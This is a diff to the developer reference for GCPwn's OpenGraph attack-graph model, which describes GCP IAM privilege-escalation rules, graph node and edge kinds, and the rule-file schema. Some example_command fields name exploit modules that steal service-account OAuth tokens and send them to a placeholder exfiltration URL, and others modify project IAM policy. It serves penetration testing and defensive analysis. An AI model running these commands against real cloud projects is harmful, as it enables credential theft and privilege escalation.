@@ -1,6 +1,6 @@
-# OpenGraph — AI Agent Reference
+# OpenGraph — Developer Reference
 
-**Who this page is for:** AI assistants and new contributors being pointed at this page to understand how GCPwn's OpenGraph works. Every major concept, correct graph shape, field semantic, and authoring invariant is here. Read this before touching any OpenGraph code or rule files.
+**Who this page is for:** contributors who want to understand or extend GCPwn's OpenGraph model and rule files. Every major concept, correct graph shape, field semantic, and authoring invariant is here. Read this before touching any OpenGraph code or rule files.
 
 ---
 
@@ -10,12 +10,12 @@
 2. **Single-perm rules:** `principal -[HAS_IAM_BINDING]→ GCPIamSimpleBinding -[RULE_NAME]→ target`. No intermediate capability. No actAs. Straight to the target.
 3. **Combo rules (via=capability):** `principal -[HAS_COMBO_BINDING]→ GCPIamMultiBinding -[RULE_NAME]→ GCPIamCapability -[RULE_NAME]→ target SA`. Use when the attacker CREATEs a resource that does not exist yet.
 4. **Combo rules (via=resource):** `principal -[HAS_COMBO_BINDING]→ GCPIamMultiBinding -[RULE_NAME]→ real-resource-node -[RULE_NAME]→ target SA`. Use when the attacker UPDATEs an existing enumerated resource.
-5. **`via` is combo-only.** Single-perm rules never have `via`. Adding it to a single-perm rule is an error.
+5. **`via` is NOT combo-only.** `via` is primarily a combo field, but single-perm rules may also carry it to steer the edge onto a real enumerated resource (`via: "resource"`) or a synthetic capability node (`via: "capability"`) instead of landing on the scope. 14 single-perm rules carry `via` today (GKE node-SA theft, Fleet gateway/cluster, Composer, Cloud SQL SSL, Developer Connect, Workstations, `UPDATE_CUSTOM_ROLE_ADD_PERMISSIONS`, `EXCHANGE_KSA_TOKEN_VIA_WIF`, …). It is parsed and honored, not ignored.
 6. **The edge kind for every hop is the rule name (SCREAMING_SNAKE_CASE).** Rules have no `edge_type` field. The `edge` field in a combo rule sets the hop edge kind and equals the rule name by convention. The terminal edge (intermediate → target SA) also equals the rule name.
 7. **`RunsAs` edges (Compute/Cloud Run/Cloud Function → SA) are independent topology edges.** They are NOT traversed during combo path resolution. Combo rules reach the SA via the `act_as` group match, not via `RunsAs`.
 8. **`GCPIamCapability` is an intermediate hop node, not a binding node.** It appears only inside combo chains (via=capability). The two binding node kinds are `GCPIamSimpleBinding` (single-perm) and `GCPIamMultiBinding` (combo).
 9. **setIamPolicy rules target the SCOPE NODE, not service accounts.** `CAN_MODIFY_PROJECT_IAM` → `GCPProject` node. `CAN_MODIFY_FOLDER_IAM` → `GCPFolder` node. `CAN_MODIFY_ORG_IAM` → `GCPOrganization` node.
-10. **The rule file is `gcpwn/mappings/og_defined_edges.json`, organized by category keys.** Top-level keys: `_schema`, `priv_escalation`, `sensitive_resource_access`, `storage_read_access`, `collapsed_role_edges`. There is no `"rules"` key. A rule is single-perm if it has `permissions` but no `requires`. It is combo if it has `requires` + `act_as`.
+10. **The rule file is `gcpwn/mappings/og_defined_edges.json` (schema version 5), organized by category keys.** Top-level keys: `_schema`, `priv_escalation`, `sensitive_resource_access`, `storage_read_access`, `collapsed_role_edges`. Inside a category, rules are grouped one level deeper by target service (`category → subcategory → RULE_NAME`); the loader flattens this and also accepts a flat `category → RULE_NAME` layout. There is no `"rules"` key. A rule is single-perm if it has `permissions` but no `requires`. It is combo if it has `requires` + `act_as`.
 
 ---
 
@@ -34,8 +34,9 @@ GCPwn builds a BloodHound-compatible attack graph from GCP IAM data. Every node 
 | Stage 1 | `stage_1_principals.py` | Seed identity nodes (users, groups, SAs) and membership edges |
 | Stage 2 | `stage_2_policy_bindings.py` + helpers | IAM policy bindings → binding nodes and dangerous-rule edges |
 | Stage 3 | `stage_3_inferred_permissions.py` | Inferred/implied permissions (replays dangerous rules over implied grants) |
-| Stage 4 | `stage_4_resource_expansion.py` | Resource topology, `ExistsInProject`, `RunsAs`, WIF pool/provider edges |
+| Stage 4 | `stage_4_resource_expansion.py` | Resource topology, `ExistsInProject`, `RunsAs`, WIF pool/provider edges (incl. `CanFederateWith` / `CanFederateAs` and `wif_exposure` badges) |
 | Stage 5 | `stage_5_allowlist_trim.py` | Prune low-signal islands (skipped when `--include-all`) |
+| Stage 6 | `stage_6_deny_policies.py` | Apply IAM Deny policies — drop / flag (`deny_policy_in_play=True`) / repoint affected edges (opt-in via `--deny-policies`) |
 
 ---
 
@@ -47,7 +48,7 @@ GCPwn builds a BloodHound-compatible attack graph from GCP IAM data. Every node 
 | --- | --- | --- |
 | `GoogleUser` | `user:<email>` | From Workspace enumeration or IAM binding data |
 | `GoogleGroup` | `group:<email>` | From Workspace enumeration or IAM binding data |
-| `GoogleWorkspaceTenant` | `workspace_tenant:<customer>` | Hub node for DWD connections |
+| `GoogleWorkspaceTenant` | `workspace_tenant:<customer>` | Hub node for domain-wide delegation (DWD) connections |
 | `PrincipalsInOrg` | `principals_in_org:<customer>` | Any authenticated Workspace user in the tenant |
 | `GCPServiceAccount` | `serviceAccount:<email>` | IAM SA; also the target node for combo rules |
 | `GCPDomainPrincipal` | `domain:<domain>` | Domain principal |
@@ -55,6 +56,7 @@ GCPwn builds a BloodHound-compatible attack graph from GCP IAM data. Every node 
 | `GCPAllAuthenticatedUsers` | `allAuthenticatedUsers` | Any Google-authenticated user |
 | `GCPPrincipalSet` | `principalSet://...` | WIF group/attribute/wildcard, CRM SA sets |
 | `GCPPrincipal` | `principal://...` (fallback) | Upgraded to specific kind when prefix is learned |
+| `GCPExternalIdentitySource` | synthetic (per WIF provider) | The external IdP/attribute condition a WIF provider trusts; source of `CanFederateWith` / `CanFederateAs` edges |
 
 ### IAM Structure Nodes
 
@@ -88,7 +90,8 @@ These structural edge kinds are emitted by the pipeline stages. They use camelCa
 | `MemberOfPrincipalSet` | SA → CRM principal set membership node |
 | `IdentityProviderInPool` | WIF provider → pool |
 | `FederatedPrincipalInPool` | WIF principal/principal-set → pool |
-| `CanFederateWith` | No-condition external identity source → WIF provider |
+| `CanFederateWith` | `GCPExternalIdentitySource` → WIF provider the provider trusts (a broad/unconditioned external identity source) |
+| `CanFederateAs` | `GCPExternalIdentitySource` → pool-wide `GCPPrincipalSet` the federated identity lands on |
 | `MemberOf` | Principal → Google Group |
 | `InDomain` | Principal → `GCPDomainPrincipal` node by email suffix |
 | `CanImpersonate` | Workspace super-admin → every Workspace user |
@@ -99,29 +102,49 @@ These structural edge kinds are emitted by the pipeline stages. They use camelCa
 | `CanJoin` | Public/org-domain → self-join-open group |
 | `CanRead` | `GCPAllUsers` → public Drive file |
 
+### WIF Exposure Badge
+
+Stage 4 tags each `GCPWorkloadIdentityProvider` / `GCPExternalIdentitySource` with blue-team-readable properties so an analyst can see at a glance how open a federation path is:
+
+| Property | Meaning |
+| --- | --- |
+| `wif_exposure_tier` | How broad the trust is: `external_unscoped` (widest), `external_conditioned`, `external_unresolved`, `external_scoped`, `external_pinned` (narrowest) |
+| `wif_exposure_source` | Where the identity comes from (e.g. the provider's issuer / IdP) |
+| `wif_exposure` | Combined badge, `tier:source` |
+
+`allUsers` is the only principal ever described as "anonymous"; broad-but-authenticated WIF trust is `external_unscoped`, not anonymous.
+
 ---
 
 ## Rule File Architecture
 
 **File:** `gcpwn/mappings/og_defined_edges.json`
 
-**Top-level keys:**
+**Schema version:** 5. (v5 added the `default_include` single-perm flag and the `sa_token_theft_without_actas` setIamPolicy flag; see the field references below.)
+
+**Top-level keys** (`category → subcategory → RULE_NAME`):
 
 ```json
 {
   "_schema": { ... },
-  "priv_escalation": { "RULE_NAME": { ... }, ... },
-  "sensitive_resource_access": { "RULE_NAME": { ... }, ... },
-  "storage_read_access": { "RULE_NAME": { ... }, ... },
+  "priv_escalation": {
+    "iam": { "CAN_IMPERSONATE_SA": { ... }, ... },
+    "compute": { "RESET_COMPUTE_STARTUP_SA": { ... }, ... }
+  },
+  "sensitive_resource_access": {
+    "secretmanager": { "CAN_READ_SECRET_DATA": { ... } },
+    "cloudkms": { ... }
+  },
+  "storage_read_access": { "CAN_READ_STORAGE_OBJECT": { ... } },
   "collapsed_role_edges": { ... }
 }
 ```
 
-Rules are organized by category, not by a flat `"rules"` dict. The loader splits single-perm from combo rules by checking for the `requires` key:
+Rules are organized by category, each grouped one level deeper by target service — not by a flat `"rules"` dict. (`storage_read_access` currently holds its one rule flat; the loader accepts either layout.) The loader splits single-perm from combo rules by checking for the `requires` key:
 - No `requires` → single-permission rule
 - Has `requires` → combo rule
 
-Default categories loaded: `priv_escalation` and `sensitive_resource_access`. The `storage_read_access` category requires `--edge-categories storage_read_access` or `--edge-categories all`.
+Default category loaded: `priv_escalation` **only**. `sensitive_resource_access` is opt-in via `--edge-categories` — **except** `CAN_READ_SECRET_DATA`, which is flagged `default_include: true` and rides along in the default edge set (the one resource-access edge on by default). The rest of `sensitive_resource_access` and all of `storage_read_access` require `--edge-categories sensitive_resource_access` / `storage_read_access` (or `--edge-categories all`).
 
 ---
 
@@ -136,12 +159,29 @@ A single-perm rule fires when one binding grants one IAM permission. No multi-ro
 | Field | Required | Description |
 | --- | --- | --- |
 | `permissions` | Yes | List of one permission (or `permission` singular, accepted) |
-| `on` | Recommended | Resource type the permission scopes against (e.g. `"service-account"`, `"computeinstance"`). If absent, the binding's scope IS the target (used for project/folder/org setIamPolicy rules). |
+| `on` | Recommended | Resource type the permission scopes against (e.g. `"service-account"`, `"computeinstance"`). setIamPolicy rules also carry it, set to the scope type itself (`"project"` / `"folder"` / `"org"` / `"service-account"`); the edge then lands on that scope node. |
 | `description` | Recommended | Human-readable description, preserved in edge properties |
 | `example_command` | Recommended | GCPwn exploit command |
 | `include_all_only` | Optional | Set `true` to suppress unless `--include-all` is passed |
+| `require_node_sa` | Optional | Single-perm only. `true` fires the edge only against `k8scluster` resources that have a node pool with a non-default SA (`config_service_account`). Suppresses meaningless paths to clusters running as the Compute Engine default SA. |
+| `via` | Optional | Steers the edge onto a real enumerated resource (`"resource"`) or a synthetic capability node (`"capability"`) instead of the scope node. 14 single-perm rules use it (see TL;DR #5). Honored by the parser, not combo-only. |
+| `default_include` | Optional | `true` loads this rule in the DEFAULT edge set even when its category isn't selected. Only `CAN_READ_SECRET_DATA` uses it today. |
+| `sa_token_theft_without_actas` | Optional (setIamPolicy rules) | `true`/`false`/`"partial"`. `false` or `"partial"` marks a resource-only setIamPolicy edge that is hidden by default and shown only with `--include-resource-iam`. |
 
-**NOT in single-perm rules:** `via`, `requires`, `act_as`, `edge`. These are combo-only.
+**NOT in single-perm rules:** `requires`, `act_as`, `edge`. These are combo-only. (`via` is allowed on single-perm rules — see above.)
+
+### Resource-only setIamPolicy rules (`--include-resource-iam`)
+
+Six `CAN_MODIFY_*_IAM` rules are flagged `sa_token_theft_without_actas: false` (or `"partial"`) because setting IAM on that resource does not by itself steal the attached SA's token — reaching the SA still needs `actAs` (captured elsewhere). These rows are **hidden by default** and shown only with `--include-resource-iam`:
+
+- `CAN_MODIFY_BUCKET_IAM`
+- `CAN_MODIFY_COMPUTE_INSTANCE_IAM`
+- `CAN_MODIFY_KMS_CRYPTOKEY_IAM`
+- `CAN_MODIFY_CLOUD_RUN_SERVICE_IAM`
+- `CAN_MODIFY_CLOUD_RUN_JOB_IAM` (`"partial"`)
+- `CAN_MODIFY_CLOUD_RUN_FUNCTION_IAM`
+
+Kept in the default graph (`sa_token_theft_without_actas: true`): the org/folder/project/SA setIamPolicy rules (`CAN_MODIFY_ORG_IAM`, `CAN_MODIFY_FOLDER_IAM`, `CAN_MODIFY_PROJECT_IAM`, `CAN_MODIFY_SA_IAM`) and `CAN_MODIFY_SECRET_MANAGER_SECRET_IAM`.
 
 **There is no `edge_type` field in any single-perm rule.** The emitted edge kind equals the rule name.
 
@@ -162,57 +202,58 @@ GCPServiceAccount: sa@example-project.iam.gserviceaccount.com
   "permissions": ["iam.serviceAccounts.getAccessToken"],
   "on": "service-account",
   "description": "Generate an OAuth2 access token for the target SA via the IAM Credentials API.",
-  "example_command": "modules exploit_generate_access_token --target-sa {target_sa} --project-id {project_id}"
+  "example_command": "modules run exploit_generate_access_token --target-sa {target_sa} --project-id {project_id}"
 }
 ```
 
-### No-on-field Example (CAN_MODIFY_PROJECT_IAM)
+### setIamPolicy Example (CAN_MODIFY_PROJECT_IAM)
 
 ```json
 "CAN_MODIFY_PROJECT_IAM": {
   "permissions": ["resourcemanager.projects.setIamPolicy"],
+  "on": "project",
   "description": "Set the IAM policy on a project, enabling arbitrary role grants.",
   "example_command": "gcloud projects set-iam-policy {project_id} policy.json"
 }
 ```
 
-No `on` field → the binding's own scope is the target. A project-level binding → `GCPProject` node. A folder-level binding → `GCPFolder` node.
+`on: "project"` names the scope type, so the edge lands on the matching scope node: `CAN_MODIFY_PROJECT_IAM` → `GCPProject`, `CAN_MODIFY_FOLDER_IAM` (`on: "folder"`) → `GCPFolder`, `CAN_MODIFY_ORG_IAM` (`on: "org"`) → `GCPOrganization`.
 
-### Complete Single-Permission Rule Inventory
+### Single-Permission Rule Inventory
 
-Rules marked *(include-all only)* are suppressed in default output.
+The rule set changes often, so this page does not hand-maintain the full list — it would go stale. Current counts (schema v5):
 
-**priv_escalation category** (default):
-
-| Edge Kind (= Rule Name) | Permission | Gated |
+| Category | Single-perm rules | Loaded by default? |
 | --- | --- | --- |
-| `CAN_MODIFY_PROJECT_IAM` | `resourcemanager.projects.setIamPolicy` | default |
-| `CAN_MODIFY_FOLDER_IAM` | `resourcemanager.folders.setIamPolicy` | default |
-| `CAN_MODIFY_ORG_IAM` | `resourcemanager.organizations.setIamPolicy` | default |
-| `CAN_MODIFY_SA_IAM` | `iam.serviceAccounts.setIamPolicy` | default |
-| `CAN_MODIFY_COMPUTE_INSTANCE_IAM` | `compute.instances.setIamPolicy` | default |
-| `CAN_MODIFY_CLOUD_RUN_FUNCTION_IAM` | `cloudfunctions.functions.setIamPolicy` | default |
-| `CAN_MODIFY_SECRET_MANAGER_SECRET_IAM` | `secretmanager.secrets.setIamPolicy` | default |
-| `CAN_IMPERSONATE_SA` | `iam.serviceAccounts.implicitDelegation` | default |
-| `CAN_CREATE_SA_ACCESS_TOKEN` | `iam.serviceAccounts.getAccessToken` | default |
-| `CAN_SIGN_JWT_AS_SA` | `iam.serviceAccounts.signJwt` | default |
-| `CAN_SIGN_BLOB_AS_SA` | `iam.serviceAccounts.signBlob` | default |
-| `CAN_CREATE_SA_OIDC_TOKEN` | `iam.serviceAccounts.getOpenIdToken` | `--include-all` only |
-| `CAN_CREATE_SA_KEY` | `iam.serviceAccountKeys.create` | default |
-| `CAN_CREATE_SA_HMAC_KEY` | `storage.hmacKeys.create` | `--include-all` only |
-| `CAN_CREATE_CLOUDBUILD_DEFAULT_IDENTITY` | `cloudbuild.builds.create` | default |
+| `priv_escalation` | 32 | Yes |
+| `sensitive_resource_access` | 11 | No — opt-in via `--edge-categories sensitive_resource_access` (or `all`), **except** `CAN_READ_SECRET_DATA`, which is `default_include` and loads by default |
+| `storage_read_access` | 1 (`CAN_READ_STORAGE_OBJECT`, `on: bucket`) | No — needs `--edge-categories storage_read_access` or `all` |
 
-**sensitive_resource_access category** (default):
+> **Note:** the "32 single-permission rules / 52 combo rules" line printed at run time is rules **EVALUATED**, not edge kinds **graphed**. The 6 resource-only setIamPolicy rules are matched (so owner/editor fan-out works) and then trimmed from the default graph unless `--include-resource-iam` is passed.
 
-| Edge Kind (= Rule Name) | Permission | Gated |
-| --- | --- | --- |
-| `CAN_READ_SECRET_DATA` | `secretmanager.versions.access` | default |
+Representative `priv_escalation` single-perm rules: `CAN_IMPERSONATE_SA`, `CAN_CREATE_SA_ACCESS_TOKEN`, `CAN_CREATE_SA_KEY`, `CAN_CREATE_SA_OIDC_TOKEN` (*`--include-all` only*), the `CAN_MODIFY_*_IAM` setIamPolicy family (project/folder/org/SA/compute-instance/cloud-run-function/cloud-run-service/cloud-run-job/secret/bucket/kms-cryptokey), `UPDATE_CUSTOM_ROLE_ADD_PERMISSIONS`, the `CAN_CREATE_/CAN_UPDATE_ACCESS_POLICY_BINDING_*` families, `EXCHANGE_KSA_TOKEN_VIA_WIF`, and the GKE node-SA theft rules (`ATTACH_GKE_POD_STEAL_NODE_SA`, `CREATE_GKE_POD_STEAL_NODE_SA`, `IMPERSONATE_SYSTEM_MASTERS_GROUP`, each `require_node_sa`). `sensitive_resource_access` covers data-read paths across BigQuery, Cloud KMS, Cloud SQL, Developer Connect, Workstations, Secret Manager and API Keys (e.g. `CAN_READ_SECRET_DATA`, `on: secrets`).
 
-**storage_read_access category** (opt-in):
+> **Note:** `CAN_SIGN_JWT_AS_SA` / `CAN_SIGN_BLOB_AS_SA` and the old `CAN_CREATE_SA_HMAC_KEY` / `CAN_CREATE_CLOUDBUILD_DEFAULT_IDENTITY` single-perm rules are **no longer in the rule set** — do not re-add them from memory.
 
-| Edge Kind (= Rule Name) | Permission | Gated |
-| --- | --- | --- |
-| `CAN_READ_STORAGE_OBJECT` | `storage.objects.get` | `--edge-categories storage_read_access` or `all` |
+To print the authoritative, current list:
+
+```bash
+python3 - <<'PY'
+import json
+d = json.load(open('gcpwn/mappings/og_defined_edges.json'))
+def walk(node):
+    for name, r in node.items():
+        if not isinstance(r, dict):
+            continue
+        if 'permissions' in r and 'requires' not in r:
+            print(name, r.get('permissions'), 'include_all_only' if r.get('include_all_only') else '')
+        elif 'permissions' not in r and 'requires' not in r:
+            walk(r)  # subcategory
+for cat in ('priv_escalation', 'sensitive_resource_access', 'storage_read_access'):
+    print(f'== {cat} ==')
+    walk(d.get(cat, {}))
+PY
+```
 
 ---
 
@@ -222,7 +263,7 @@ Combo rules require permissions from multiple distinct IAM bindings. The attacke
 
 ### Key: Both Hops Use the Rule Name
 
-In `og_defined_edges.json` schema v3, combo rules have an `edge` field set to the rule name, and no `edge_type` field. The parser falls back to the rule name for the terminal edge when `edge_type` is absent. Result: **both the hop edge and the terminal edge emit the rule name as the edge kind.**
+In `og_defined_edges.json` schema v5, combo rules have an `edge` field set to the rule name, and no `edge_type` field. The parser falls back to the rule name for the terminal edge when `edge_type` is absent. Result: **both the hop edge and the terminal edge emit the rule name as the edge kind.**
 
 ```
 GCPIamMultiBinding -[RULE_NAME]-> GCPIamCapability -[RULE_NAME]-> target SA
@@ -238,7 +279,7 @@ GCPIamMultiBinding -[RULE_NAME]-> GCPIamCapability -[RULE_NAME]-> target SA
   "act_as": { "permissions": ["iam.serviceAccounts.actAs"], "on": "service-account" },
   "edge": "RULE_NAME",
   "via": "capability | resource",
-  "same_project_sa_required": true,
+  "same_project_required": true,
   "description": "...",
   "example_command": "..."
 }
@@ -252,7 +293,10 @@ GCPIamMultiBinding -[RULE_NAME]-> GCPIamCapability -[RULE_NAME]-> target SA
 | `act_as` | Yes | The `actAs` permission group. Always `{ "permissions": ["iam.serviceAccounts.actAs"], "on": "service-account" }` |
 | `edge` | Yes | The edge kind emitted from `GCPIamMultiBinding` to the **intermediate** hop node (capability or resource). Set to the rule name by convention. |
 | `via` | Yes | `"capability"` if the intermediate node is synthetic (CREATE path). `"resource"` if the intermediate node is an existing enumerated resource (UPDATE/existing path). |
-| `same_project_sa_required` | Optional | Default `true`. Set `false` to allow cross-project SA targets (must also pass `--cross-sa-project-allowed`). |
+| `requires_resource_exists` | Optional | In the v5 `combo_fields` list. `true` requires a matching enumerated resource to exist in the DB before the edge fires (used by `via=capability` rules that still need a real precondition resource). |
+| `capability_resource_type` | Optional | In the v5 `combo_fields` list. Resource type the synthetic capability node is keyed against. |
+| `same_project_required` | Optional | Default `true`. Set `false` to allow cross-project SA targets (must also pass `--cross-sa-project-allowed`). Code-supported, but **not** in the documented v5 `combo_fields` list in `_schema`. |
+| `status_in` | Optional (per `requires` element) | Filter the intermediate resource by status (e.g. `["RUNNING"]`). Listed in v5 `combo_fields` as a `requires` element sub-key. |
 | `description` | Recommended | Human-readable description |
 | `example_command` | Recommended | GCPwn exploit command |
 
@@ -282,10 +326,7 @@ GCPServiceAccount: target-sa@example-project.iam.gserviceaccount.com
 "CREATE_AND_INVOKE_CLOUDFUNCTION_AS_SA": {
   "requires": [
     {
-      "permissions": [
-        "cloudfunctions.functions.create",
-        "cloudfunctions.functions.sourceCodeSet"
-      ],
+      "permissions": ["cloudfunctions.functions.create"],
       "on": "cloudfunction"
     },
     {
@@ -299,13 +340,13 @@ GCPServiceAccount: target-sa@example-project.iam.gserviceaccount.com
   },
   "edge": "CREATE_AND_INVOKE_CLOUDFUNCTION_AS_SA",
   "via": "capability",
-  "same_project_sa_required": true,
+  "same_project_required": true,
   "description": "Deploy a new Cloud Function bound to the target SA and invoke it to exfiltrate the SA's OAuth token.",
-  "example_command": "modules exploit_cloudfunctions_function_as_sa --project-id {project_id} --target-sa {target_sa} --create --exfil-url https://BURP_COLLAB"
+  "example_command": "modules run exploit_cloudfunctions_function_as_sa --project-id {project_id} --target-sa {target_sa} --create --exfil-url https://EXFIL_URL"
 }
 ```
 
-Note: the `requires` list has TWO groups (create+sourceCodeSet, then call). Multiple groups combine — all must be satisfied.
+Note: the `requires` list has TWO groups (create, then call). Multiple groups combine — all must be satisfied.
 
 ---
 
@@ -384,7 +425,7 @@ The terminal edge source is the **real resource node**, not the `GCPIamMultiBind
   "edge": "RESET_COMPUTE_STARTUP_SA",
   "via": "resource",
   "description": "Inject a startup script into a RUNNING Compute Engine instance and reset it to execute code as the instance's attached service account.",
-  "example_command": "modules exploit_compute_instance_as_sa --project-id {project_id} --instance-name {target_resource} --exfil-url https://BURP_COLLAB --mode startup-script"
+  "example_command": "modules run exploit_compute_instance_as_sa --method reset_meta --instance-name {target_resource} --zone {zone} --exfil-url https://EXFIL_URL"
 }
 ```
 
@@ -393,7 +434,8 @@ The terminal edge source is the **real resource node**, not the `GCPIamMultiBind
 The `requires` group **MUST include `on: "<resource_token>"`**. Without it, the `hop_selector` is empty and the intermediate node resolves to the project scope instead of the actual resource. The rule fires but points at the wrong node.
 
 Supported `on` tokens for current `via=resource` rules:
-- `computeinstance` — three rules (RESET/START/IAP_TUNNEL); stage 4 emits `RunsAs` edges for compute
+- `computeinstance` — two rules (`RESET_COMPUTE_STARTUP_SA` / `START_COMPUTE_STARTUP_SA`); stage 4 emits `RunsAs` edges for compute
+- `cloudrunjob` / `cloudrunworkerpool` / `cloudrunservice` — the `SSH_CLOUDRUN_*_AS_SA` rules; stage 4 emits `RunsAs` edges for Cloud Run
 - `cloudtasksqueue` — one rule (`CREATE_CLOUDTASKS_TASK_ON_EXISTING_QUEUE_AS_SA`); the SA target comes from the `act_as` group match, not `RunsAs`
 
 If adding a `via=resource` rule whose intermediate resource carries an SA identity (e.g. a VM that runs as an SA), also add `RunsAs` edge emission in `stage_4_resource_expansion.py` so the topology edge appears in the graph. Resources whose SA target is determined purely by the attacker's `actAs` permission (like Cloud Tasks queue + HTTP task) do not require `RunsAs` edges.
@@ -422,74 +464,58 @@ The relationship between the two:
 
 ---
 
-## Complete Combo Rule Inventory
+## Combo Rule Inventory
 
-### via=capability (CREATE paths) — 41 rules
+`priv_escalation` holds **46 `via=capability`** combo rules (CREATE-a-new-resource paths) and **6 `via=resource`** combo rules (use-an-existing-resource paths). (These 52 combo rules plus the 32 single-perm rules are the "32 single-permission rules / 52 combo rules" line printed at run time — a count of rules **evaluated**, not edge kinds **graphed**; the 6 resource-only setIamPolicy rules are trimmed from the default graph unless `--include-resource-iam` is passed.) The capability set is large and grows most releases (Cloud Function/Run/Build, Scheduler, Tasks, Workflows, Batch, Dataproc, Dataflow, Dataplex, Vertex AI, App Engine, Composer, Workbench/Notebooks, TPU, Workstations, Data Fusion, Cloud Deploy, Deployment/Infra Manager, VM Migration, API Gateway, Firebase, WIF impersonation, …), so it is not hand-listed here. Print the current set:
 
-| Edge Kind (= Rule Name) | Description |
-| --- | --- |
-| `INJECT_SSH_KEY_PROJECT_METADATA` | Inject SSH key via project-level common instance metadata → SSH any project VM |
-| `CREATE_AND_INVOKE_CLOUDFUNCTION_AS_SA` | Create + invoke Cloud Function with attached SA |
-| `UPDATE_AND_INVOKE_CLOUDFUNCTION_AS_SA` | Update + invoke existing Cloud Function to swap in malicious code (capability path) |
-| `CREATE_CLOUDSCHEDULER_JOB_AS_SA` | Create Cloud Scheduler job bound to target SA |
-| `CREATE_CLOUDBUILD_AS_SA` | Submit Cloud Build build pinned to target SA |
-| `CREATE_CLOUDRUN_SERVICE_AS_SA` | Deploy Cloud Run service bound to target SA |
-| `UPDATE_CLOUDRUN_SERVICE_AS_SA` | Update existing Cloud Run service to attach target SA + invoke (capability path) |
-| `CREATE_CLOUDRUN_JOB_AS_SA` | Create Cloud Run job bound to target SA |
-| `UPDATE_CLOUDRUN_JOB_AS_SA` | Update existing Cloud Run job to attach target SA + run (capability path) |
-| `CREATE_CLOUDRUN_WORKERPOOL_AS_SA` | Create Cloud Run worker pool bound to target SA |
-| `CREATE_CLOUDTASKS_TASK_AS_SA` | Enqueue Cloud Tasks task that runs as target SA (new queue) |
-| `CREATE_CLOUDWORKFLOWS_EXECUTION_AS_SA` | Create Cloud Workflows execution as target SA |
-| `CREATE_BATCH_JOB_AS_SA` | Submit Batch job bound to target SA |
-| `CREATE_DATAPROC_BATCH_AS_SA` | Submit Dataproc Serverless batch bound to target SA |
-| `CREATE_DATAPROC_WORKFLOW_TEMPLATE_AS_SA` | Instantiate Dataproc Workflow Template bound to target SA |
-| `CREATE_DATAFLOW_JOB_AS_SA` | Launch Dataflow streaming/batch job bound to target SA |
-| `CREATE_DATAFLOW_DATAPIPELINE_AS_SA` | Create + trigger Dataflow Data Pipeline bound to target SA |
-| `CREATE_DATAPLEX_TASK_AS_SA` | Create Dataplex Spark task bound to target SA |
-| `CREATE_VERTEX_CUSTOM_JOB_AS_SA` | Submit Vertex AI Custom Training job bound to target SA |
-| `CREATE_VERTEX_PIPELINE_JOB_AS_SA` | Run Vertex AI Pipeline bound to target SA |
-| `CREATE_VERTEX_REASONING_ENGINE_AS_SA` | Deploy Vertex AI Reasoning Engine bound to target SA |
-| `CREATE_VERTEX_ENDPOINT_AS_SA` | Deploy model to Vertex AI Endpoint bound to target SA |
-| `CREATE_APPENGINE_VERSION_AS_SA` | Deploy App Engine version bound to target SA |
-| `UPDATE_APPENGINE_APPLICATION_AS_SA` | PATCH App Engine application-level SA field to swap in target SA |
-| `CREATE_COMPOSER_ENV_AS_SA` | Create Cloud Composer environment with target SA attached |
-| `CREATE_APP_INTEGRATION_AS_SA` | Create Application Integration workflow that runs as target SA |
-| `CREATE_FIREBASE_BACKEND_AS_SA` | Create Firebase App Hosting backend bound to target SA |
-| `CREATE_WORKBENCH_INSTANCE_AS_SA` | Create Vertex AI Workbench instance with target SA attached |
-| `CREATE_NOTEBOOKS_EXECUTION_AS_SA` | Submit Notebooks execution bound to target SA |
-| `CREATE_TPU_NODE_AS_SA` | Create TPU node with target SA attached |
-| `CREATE_WORKSTATION_AS_SA` | Create Cloud Workstation with target SA in startup script |
-| `CREATE_DATAFUSION_INSTANCE_AS_SA` | Create Cloud Data Fusion instance with target SA as Dataproc SA |
-| `CREATE_CLOUDDEPLOY_RELEASE_AS_SA` | Create Cloud Deploy release that executes as target SA |
-| `CREATE_DEPLOYMENTMANAGER_DEPLOYMENT_AS_SA` | Create Deployment Manager deployment that runs as target SA |
-| `CREATE_INFRAMANAGER_DEPLOYMENT_AS_SA` | Create Infrastructure Manager deployment bound to target SA |
-| `CREATE_VMMIGRATION_IMAGE_IMPORT_AS_SA` | Create VM Migration image import job bound to target SA |
-| `CREATE_VMMIGRATION_MIGRATING_VM_AS_SA` | Create migrating VM resource bound to target SA |
-| `CONFIGURE_WORKLOAD_IDENTITY_IMPERSONATION` | Create WIF pool + provider to map attacker-controlled external identity to target SA |
-| `CREATE_CLOUDBUILD_TRIGGER_AS_SA` | Create Cloud Build trigger that runs as target SA |
-| `CREATE_APIGATEWAY_OIDC_AS_SA` | Create API Gateway with OIDC SA binding to target SA |
+```bash
+python3 - <<'PY'
+import json
+d = json.load(open('gcpwn/mappings/og_defined_edges.json'))
+def walk(node, out):
+    for name, r in node.items():
+        if not isinstance(r, dict):
+            continue
+        if r.get('requires'):
+            out.setdefault(r.get('via', '?'), []).append(name)
+        elif 'permissions' not in r:
+            walk(r, out)
+out = {}
+walk(d['priv_escalation'], out)
+for via, names in out.items():
+    print(f'== via={via} ({len(names)}) ==')
+    for n in sorted(names):
+        print(' ', n)
+PY
+```
 
-### via=resource (UPDATE/existing paths) — 4 rules
+### via=resource (UPDATE / existing-resource paths) — 6 rules
 
-| Edge Kind (= Rule Name) | Intermediate Resource | Description |
+The intermediate node is a real enumerated resource; every `requires` group carries `on` (see below).
+
+| Edge Kind (= Rule Name) | Intermediate Resource | Notes |
 | --- | --- | --- |
-| `RESET_COMPUTE_STARTUP_SA` | `computeinstance` (RUNNING) | Inject startup script + reset RUNNING VM |
-| `START_COMPUTE_STARTUP_SA` | `computeinstance` (STOPPED) | Inject startup script + start STOPPED VM |
-| `IAP_TUNNEL_TO_VM_SA` | `computeinstance` (RUNNING) | IAP-tunnel into RUNNING VM + steal SA token |
-| `CREATE_CLOUDTASKS_TASK_ON_EXISTING_QUEUE_AS_SA` | `cloudtasksqueue` | Enqueue a task on an existing Cloud Tasks queue that runs as target SA |
+| `RESET_COMPUTE_STARTUP_SA` | `computeinstance` (`status_in: RUNNING`) | Inject startup script + reset RUNNING VM |
+| `START_COMPUTE_STARTUP_SA` | `computeinstance` (`status_in: STOPPED`) | Inject startup script + start STOPPED VM |
+| `SSH_CLOUDRUN_JOB_AS_SA` | `cloudrunjob` | SSH into an existing Cloud Run job executing as target SA |
+| `SSH_CLOUDRUN_WORKERPOOL_AS_SA` | `cloudrunworkerpool` | SSH into an existing Cloud Run worker pool as target SA |
+| `SSH_CLOUDRUN_SERVICE_AS_SA` | `cloudrunservice` (+ `project`-scope group) | SSH into an existing Cloud Run service as target SA |
